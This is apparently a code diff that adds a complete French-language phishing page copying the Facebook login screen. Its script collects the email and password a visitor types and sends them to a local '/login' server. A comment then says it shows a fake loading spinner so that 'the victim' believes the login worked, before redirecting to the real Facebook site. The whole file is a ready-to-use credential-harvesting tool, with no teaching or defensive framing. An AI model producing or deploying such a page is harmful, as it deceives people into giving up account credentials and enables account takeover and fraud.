@@ -1,0 +1,193 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Facebook - Connexion</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      font-family: Helvetica, Arial, sans-serif;
+      background: #f0f2f5;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+    .container {
+      display: flex;
+      width: 980px;
+      max-width: 100%;
+    }
+    .left {
+      flex: 1;
+      padding: 40px;
+      color: #1c1e21;
+    }
+    .left h1 {
+      font-size: 56px;
+      color: #1877f2;
+      font-weight: 800;
+      margin-bottom: 16px;
+    }
+    .left p {
+      font-size: 24px;
+      line-height: 1.3;
+      color: #1c1e21;
+    }
+    .right {
+      background: #fff;
+      width: 396px;
+      padding: 20px;
+      border-radius: 8px;
+      box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+      text-align: center;
+    }
+    .right h2 {
+      color: #1877f2;
+      font-size: 32px;
+      font-weight: 600;
+      margin-bottom: 8px;
+    }
+    .right p.sub {
+      color: #606770;
+      font-size: 15px;
+      margin-bottom: 16px;
+    }
+    input[type="text"], input[type="password"] {
+      width: 100%;
+      padding: 14px;
+      font-size: 17px;
+      border: 1px solid #dddfe2;
+      border-radius: 6px;
+      margin-bottom: 10px;
+      outline: none;
+    }
+    input[type="text"]:focus, input[type="password"]:focus {
+      border-color: #1877f2;
+      box-shadow: 0 0 0 2px #e7f3ff;
+    }
+    .btn-login {
+      width: 100%;
+      background: #1877f2;
+      color: #fff;
+      font-size: 20px;
+      font-weight: 600;
+      border: none;
+      border-radius: 6px;
+      padding: 12px;
+      cursor: pointer;
+      margin-top: 4px;
+    }
+    .btn-login:hover { background: #166fe5; }
+    .forgot {
+      color: #1877f2;
+      font-size: 14px;
+      margin-top: 14px;
+      display: block;
+      text-decoration: none;
+    }
+    .divider {
+      display: flex;
+      align-items: center;
+      color: #606770;
+      font-size: 13px;
+      margin: 16px 0;
+    }
+    .divider::before, .divider::after {
+      content: "";
+      flex: 1;
+      height: 1px;
+      background: #dddfe2;
+    }
+    .divider { gap: 8px; }
+    .btn-signup {
+      width: 100%;
+      background: #42b72a;
+      color: #fff;
+      font-size: 15px;
+      font-weight: 600;
+      border: none;
+      border-radius: 6px;
+      padding: 10px;
+      cursor: pointer;
+    }
+    .secure-note {
+      margin-top: 12px;
+      font-size: 12px;
+      color: #90949c;
+    }
+    .spinner {
+      display: none;
+      margin: 20px auto;
+      width: 36px;
+      height: 36px;
+      border: 4px solid #e7f3ff;
+      border-top-color: #1877f2;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+    @media (max-width: 900px) {
+      .left { display: none; }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="left">
+      <h1>facebook</h1>
+      <p>Facebook aide à partager et à garder contact avec les personnes qui comptent pour vous.</p>
+    </div>
+    <div class="right">
+      <h2>Facebook</h2>
+      <p class="sub">Connectez-vous pour continuer</p>
+      <form id="loginForm" action="/login" method="POST">
+        <input type="text" id="email" name="email" placeholder="Adresse e-mail ou numéro de téléphone" autocomplete="username" required />
+        <input type="password" id="password" name="password" placeholder="Mot de passe" autocomplete="current-password" required />
+        <button type="submit" class="btn-login" id="submitBtn">Se connecter</button>
+      </form>
+      <a href="#" class="forgot">Mot de passe oublié ?</a>
+      <div class="divider">ou</div>
+      <button type="button" class="btn-signup">Créer un nouveau compte</button>
+      <p class="secure-note">🔒 Connexion sécurisée (SSL)</p>
+      <div class="spinner" id="spinner"></div>
+    </div>
+  </div>
+
+  <script>
+    const form = document.getElementById('loginForm');
+    const spinner = document.getElementById('spinner');
+    const submitBtn = document.getElementById('submitBtn');
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const email = document.getElementById('email').value;
+      const password = document.getElementById('password').value;
+
+      // Envoi en arrière-plan au serveur Python
+      try {
+        await fetch('/login', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ email, password })
+        });
+      } catch (err) {
+        // Si fetch ne marche pas, on fait un fallback form classique
+        form.action = '/login';
+        form.submit();
+        return;
+      }
+
+      // Simulation de connexion pour que la victime croie que ça marche
+      submitBtn.style.display = 'none';
+      spinner.style.display = 'block';
+
+      setTimeout(() => {
+        alert('Redirection vers Facebook... (vous pouvez fermer cette page)');
+        window.location.href = 'https://www.facebook.com/login.php';
+      }, 2500);
+    });
+  </script>
+</body>
+</html>
